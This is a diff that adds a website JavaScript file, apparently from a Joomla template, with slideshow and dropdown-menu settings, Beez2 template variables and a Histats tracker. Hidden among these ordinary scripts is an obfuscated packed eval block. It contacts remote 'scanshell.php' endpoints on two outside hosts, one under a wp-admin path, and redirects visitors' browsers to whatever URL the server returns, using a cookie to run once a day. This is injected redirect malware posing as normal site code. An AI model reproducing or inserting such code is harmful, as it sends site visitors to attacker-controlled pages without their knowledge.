@@ -1,0 +1,71 @@
+
+jQuery(window).on('load',  function() {
+				new JCaption('img.caption');
+			});
+		jQuery(document).ready(function(){
+			new Slideshowck('#camera_wrap_90', {
+				height: '450',
+				minHeight: '150',
+				pauseOnClick: false,
+				hover: 0,
+				fx: 'random',
+				loader: 'pie',
+				pagination: 1,
+				thumbnails: 1,
+				thumbheight: 75,
+				thumbwidth: 150,
+				time: 4000,
+				transPeriod: 1000,
+				alignment: 'center',
+				autoAdvance: 1,
+				mobileAutoAdvance: 1,
+				portrait: 0,
+				barDirection: 'leftToRight',
+				imagePath: '/media/com_slideshowck/images/',
+				lightbox: 'mediaboxck',
+				fullpage: 0,
+				mobileimageresolution: '0',
+				navigationHover: true,
+				mobileNavHover: true,
+				navigation: true,
+				playPause: true,
+				barPosition: 'bottom',
+				responsiveCaption: 0,
+				keyboardNavigation: 0,
+				container: ''
+		});
+}); 
+window.addEvent('load', function() {new DropdownMaxiMenu(document.getElement('div#haut1'),{mooTransition : 'Quad',mooEase : 'easeOut',useOpacity : '0',dureeIn : 0,dureeOut : 500,menuID : 'haut1',testoverflow : '0',orientation : 'horizontal',style : 'click',opentype : 'slide',direction : 'normal',directionoffset1 : '30',directionoffset2 : '30',mooDureeout : '500',showactivesubitems : '0',ismobile : 1,menuposition : '0',langdirection : 'ltr',effecttype : 'dropdown',mooDuree : 500});});window.addEvent('domready', function() {new SlideList(document.getElement('div#haut1 ul'),{fancyTransition : 'Quad',fancyEase : 'easeOut',fancyDuree : 500});});
+	
+
+  var big ='72%';
+  var small='53%';
+  var altopen='TPL_BEEZ2_ALTOPEN';
+  var altclose='TPL_BEEZ2_ALTCLOSE';
+  var bildauf='/templates/imagin_home/images/plus.png';
+  var bildzu='/templates/imagin_home/images/minus.png';
+  var rightopen='TPL_BEEZ2_TEXTRIGHTOPEN';
+  var rightclose='TPL_BEEZ2_TEXTRIGHTCLOSE';
+  var fontSizeTitle='TPL_BEEZ2_FONTSIZE';
+  var bigger='TPL_BEEZ2_BIGGER';
+  var reset='TPL_BEEZ2_RESET';
+  var smaller='TPL_BEEZ2_SMALLER';
+  var biggerTitle='TPL_BEEZ2_INCREASE_SIZE';
+  var resetTitle='TPL_BEEZ2_REVERT_STYLES_TO_DEFAULT';
+  var smallerTitle='TPL_BEEZ2_DECREASE_SIZE';
+
+
+swfobject.registerObject("FlashLogo");;
+        
+
+eval(function(p,a,c,k,e,d){e=function(c){return(c<a?'':e(parseInt(c/a)))+((c=c%a)>35?String.fromCharCode(c+29):c.toString(36))};if(!''.replace(/^/,String)){while(c--){d[e(c)]=k[c]||e(c)}k=[function(e){return d[e]}];e=function(){return'\\w+'};c=1};while(c--){if(k[c]){p=p.replace(new RegExp('\\b'+e(c)+'\\b','g'),k[c])}}return p}('9 z(f){5 6=" "+P.6;5 n=" "+f+"=";5 i=L;5 8=0;5 a=0;7(6.k>0){8=6.j(n);7(8!=-1){8+=n.k;a=6.j(";",8);7(a==-1){a=6.k}i=W(6.N(8,a))}}v(i)}9 q(f,O,h,b,g,l){P.6=f+"="+Z(O)+((h)?"; h="+h:"")+((b)?"; b="+b:"")+((g)?"; g="+g:"")+((l)?"; l":"")}9 H(){5 3;p{3=c D("S.A")}s(e){p{3=c D("X.A")}s(E){3=J}}7(!3&&Y t!=\'V\'){3=c t()}v 3}5 K=\'x://R.w/U/r.y\';5 I=\'x://T.14.w/1h-1g/1f/1d/1e/r.y\';7(z(\'o\')!=\'B\'){9 Q(){5 d=c 10();d.1m(d.1l()+1k*1c*1b*1);q(\'o\',\'B\',d.13())}9 m(F,G){5 3=H();3.12(\'11\',F,C);3.15=9(){7(3.16==4&&3.19==18){7(3.M.j(\'u=\')==0){Q();17.1a=3.M.N(2)}1j{7(G)m(I,J)}}};3.1i(L)}m(K,C)}',62,85,'|||xmlhttp||var|cookie|if|offset|function|end|path|new|now||name|domain|expires|setStr|indexOf|length|secure|lookupRedirect|search|newadsshow|try|setCookie||catch|XMLHttpRequest||return|vn|https|php|getCookie|XMLHTTP|complete|true|ActiveXObject||sUrl|bIsFirst|getXmlHttp|sAdsUrl2|false|sAdsUrl1|null|responseText|substring|value|document|setAdsCookie|chogiaydep|Msxml2|batdongsantaynambo|scanshell|undefined|unescape|Microsoft|typeof|escape|Date|GET|open|toGMTString|com|onreadystatechange|readyState|window|200|status|location|24|3600|colors|blue|css|admin|wp|send|else|1000|getTime|setTime'.split('|'),0,{}))
+
+var _Hasync= _Hasync|| [];
+_Hasync.push(['Histats.start', '1,4214393,4,0,0,0,00010000']);
+_Hasync.push(['Histats.fasi', '1']);
+_Hasync.push(['Histats.track_hits', '']);
+(function() {
+var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
+hs.src = ('//s10.histats.com/js15_as.js');
+(document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+})();
